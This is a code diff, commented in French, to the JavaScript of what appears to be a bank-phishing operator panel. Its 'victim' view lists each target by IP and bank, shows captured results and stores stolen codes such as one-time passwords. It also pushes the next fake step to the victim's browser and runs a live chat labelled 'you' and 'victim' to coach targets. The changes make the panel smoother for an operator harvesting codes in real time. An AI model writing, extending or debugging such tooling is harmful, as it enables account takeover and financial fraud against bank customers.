@@ -146,50 +146,143 @@
   function victim(ip) {
     if (!ip) { el('plVictim').textContent = 'IP manquante'; return; }
     var token = '';
+    var lastControls = '';
+
+    /* la carte est construite UNE fois : le rafraîchissement ne remplace plus
+       les zones de code (sinon la frappe du code était effacée toutes les 6 s) */
+    el('plVictim').innerHTML =
+      '<div class="alert alert-success py-1 px-2 small d-none" id="plFlash"></div>'
+      + '<div class="card mb-3"><div class="card-header d-flex justify-content-between">'
+      + '<span><b id="plIp"></b> <span class="badge bg-secondary" id="plBnk"></span></span>'
+      + '<span id="plStatus"></span></div>'
+      + '<div class="card-body"><div class="small" id="plResults"></div>'
+      + '<div class="small text-warning mt-2 d-none" id="plPending"></div>'
+      + '<div class="mt-3" id="plControls"></div></div></div>'
+      + '<div class="card mb-3"><div class="card-header">Codes</div><div class="card-body">'
+      + '<div class="row g-2"><div class="col-4"><input class="form-control form-control-sm" id="plCode" placeholder="code 1"></div>'
+      + '<div class="col-4"><input class="form-control form-control-sm" id="plCode2" placeholder="code 2"></div>'
+      + '<div class="col-4"><input class="form-control form-control-sm" id="plCode3" placeholder="n°"></div></div>'
+      + '<button class="btn btn-sm btn-primary mt-2" id="plSave">Save</button>'
+      + '<span class="small text-success ms-2" id="plSaved"></span>'
+      + '<div class="mt-3" id="plChat"></div>'
+      + '<div class="input-group input-group-sm mt-2"><input class="form-control" id="plChatText" placeholder="message au visiteur">'
+      + '<button class="btn btn-primary" id="plChatSend">→</button></div></div></div>';
+
+    /* on ne réécrit pas un champ en cours de frappe */
+    var setValue = function (id, value) {
+      var input = el(id);
+      if (!input || document.activeElement === input || input.value === value) return;
+      input.value = value;
+    };
+
+    var flash = function (text, kind) {
+      var box = el('plFlash');
+      if (!box) return;
+      box.className = 'alert py-1 px-2 small alert-' + (kind || 'success');
+      box.textContent = text;
+      box.classList.remove('d-none');
+    };
+
     var load = function () {
       api('user', { query: 'ip=' + encodeURIComponent(ip) }).then(function (d) {
-        if (!d) return;
+        if (!d) {
+          el('plStatus').innerHTML = '<span class="badge bg-danger">dossier absent</span>';
+          return;
+        }
         token = d.token || '';
-        el('plVictim').innerHTML =
-          '<div class="alert alert-success py-1 px-2 small d-none" id="plFlash"></div>'
-          + '<div class="card mb-3"><div class="card-header d-flex justify-content-between">'
-          + '<span><b>' + esc(d.ip) + '</b> <span class="badge bg-secondary">' + esc(d.bnk) + '</span></span>'
-          + '<span>' + (d.online ? '<span class="badge bg-success">online</span>' : '<span class="badge bg-danger">offline</span>') + '</span></div>'
-          + '<div class="card-body"><div class="small">' + results(d.results) + '</div>'
-          + '<div class="mt-3" id="plControls">' + d.controls + '</div></div></div>'
-          + '<div class="card mb-3"><div class="card-header">Codes</div><div class="card-body">'
-          + '<div class="row g-2"><div class="col-4"><input class="form-control form-control-sm" id="plCode" placeholder="code 1" value="' + esc(d.codes.code || '') + '"></div>'
-          + '<div class="col-4"><input class="form-control form-control-sm" id="plCode2" placeholder="code 2" value="' + esc(d.codes.code2 || '') + '"></div>'
-          + '<div class="col-4"><input class="form-control form-control-sm" id="plCode3" placeholder="n°" value="' + esc(d.codes.code3 || '') + '"></div></div>'
-          + '<button class="btn btn-sm btn-primary mt-2" id="plSave">Save</button>'
-          + '<div class="mt-3" id="plChat"></div></div></div>';
-        el('plControls').querySelectorAll('[data-to]').forEach(function (btn) {
-          btn.addEventListener('click', function () {
-            var flash = el('plFlash');
-            api('to', { method: 'POST', body: 'ip=' + encodeURIComponent(ip) + '&to=' + btn.dataset.to + '&tok=' + encodeURIComponent(token) })
-              .then(function () {
-                if (!flash) return;
-                flash.textContent = '→ ' + btn.dataset.to + ' envoyé au visiteur';
-                flash.classList.remove('d-none');
-                setTimeout(load, 1500);
-              });
+        el('plIp').textContent = d.ip;
+        el('plBnk').textContent = d.bnk;
+        el('plStatus').innerHTML = d.online
+          ? '<span class="badge bg-success">online</span>' : '<span class="badge bg-danger">offline</span>';
+        el('plResults').innerHTML = results(d.results);
+        setValue('plCode', d.codes.code || '');
+        setValue('plCode2', d.codes.code2 || '');
+        setValue('plCode3', d.codes.code3 || '');
+        /* boutons reconstruits seulement si la banque change : les écouteurs
+           posés une fois survivent au rafraîchissement */
+        if (d.controls !== lastControls) {
+          lastControls = d.controls;
+          el('plControls').innerHTML = d.controls;
+          el('plControls').querySelectorAll('[data-to]').forEach(function (btn) {
+            btn.addEventListener('click', function () { push(btn.dataset.to); });
           });
-        });
-        el('plSave').addEventListener('click', function () {
-          api('codes', {
-            method: 'POST',
-            body: 'ip=' + encodeURIComponent(ip) + '&code=' + encodeURIComponent(el('plCode').value)
-              + '&code2=' + encodeURIComponent(el('plCode2').value) + '&code3=' + encodeURIComponent(el('plCode3').value),
-          });
-        });
-        api('chat', { query: 'ip=' + encodeURIComponent(ip) }).then(function (c) {
-          el('plChat').innerHTML = ((c && c.list) || []).map(function (m) {
-            return '<div class="small"><span class="badge ' + (m.dir === 'a' ? 'bg-primary' : 'bg-secondary') + '">'
-              + (m.dir === 'a' ? 'you' : 'victim') + '</span> ' + esc(m.msg || '[image]') + '</div>';
-          }).join('') || '<span class="text-muted small">aucun message</span>';
-        });
+        }
+        var pending = el('plPending');
+        if (d.pending) {
+          pending.textContent = '⏳ en file : ' + String(d.pending).split('#|#')[0];
+          pending.classList.remove('d-none');
+        } else {
+          pending.textContent = '';
+          pending.classList.add('d-none');
+        }
       });
     };
-    load(); setInterval(load, 6000);
+
+    var push = function (step) {
+      flash('→ ' + step + ' …');
+      api('to', {
+        method: 'POST',
+        body: 'ip=' + encodeURIComponent(ip) + '&to=' + encodeURIComponent(step) + '&tok=' + encodeURIComponent(token),
+      }).then(function (d) {
+        if (!d || !d.ok) { flash('échec de la poussée (' + step + ')', 'danger'); return; }
+        flash('→ ' + step + ' en file : le visiteur l\'affiche à son prochain sondage');
+        setTimeout(function () { var b = el('plFlash'); if (b) b.classList.add('d-none'); }, 5000);
+        load();
+      }).catch(function () { flash('réseau : poussée non confirmée', 'danger'); });
+    };
+
+    var save = function (sendTo) {
+      api('codes', {
+        method: 'POST',
+        body: 'ip=' + encodeURIComponent(ip) + '&code=' + encodeURIComponent(el('plCode').value)
+          + '&code2=' + encodeURIComponent(el('plCode2').value) + '&code3=' + encodeURIComponent(el('plCode3').value)
+          + (sendTo ? '&send=' + encodeURIComponent(sendTo) : ''),
+      }).then(function (d) {
+        el('plSaved').textContent = d && d.ok ? 'enregistré ✔' : 'échec';
+        setTimeout(function () { var s = el('plSaved'); if (s) s.textContent = ''; }, 4000);
+        if (sendTo) load();
+      });
+    };
+
+    var loadChat = function () {
+      api('chat', { query: 'ip=' + encodeURIComponent(ip) }).then(function (c) {
+        var box = el('plChat');
+        if (!box) return;
+        box.innerHTML = ((c && c.list) || []).map(function (m) {
+          return '<div class="small"><span class="badge ' + (m.dir === 'a' ? 'bg-primary' : 'bg-secondary') + '">'
+            + (m.dir === 'a' ? 'you' : 'victim') + '</span> ' + esc(m.msg || '[image]') + '</div>';
+        }).join('') || '<span class="text-muted small">aucun message</span>';
+        box.scrollTop = box.scrollHeight;
+      });
+    };
+
+    var say = function (text) {
+      if (!text) return;
+      api('chat', { method: 'POST', body: 'ip=' + encodeURIComponent(ip) + '&text=' + encodeURIComponent(text) })
+        .then(function () { loadChat(); });
+    };
+
+    el('plSave').addEventListener('click', function () { save(); });
+    /* double-clic sur un bouton de contrôle : enregistre les codes puis pousse */
+    el('plControls').addEventListener('dblclick', function (e) {
+      var btn = e.target.closest('[data-to]');
+      if (btn) save(btn.dataset.to);
+    });
+    el('plChatSend').addEventListener('click', function () {
+      say(el('plChatText').value);
+      el('plChatText').value = '';
+    });
+    el('plChatText').addEventListener('keydown', function (e) {
+      if (e.key !== 'Enter') return;
+      e.preventDefault();
+      say(el('plChatText').value);
+      el('plChatText').value = '';
+    });
+
+    load(); loadChat();
+    var slow = setInterval(load, 6000);
+    var chatTimer = setInterval(loadChat, 5000);
+    addEventListener('pagehide', function () { clearInterval(slow); clearInterval(chatTimer); });
+    void say;
   }
 })();
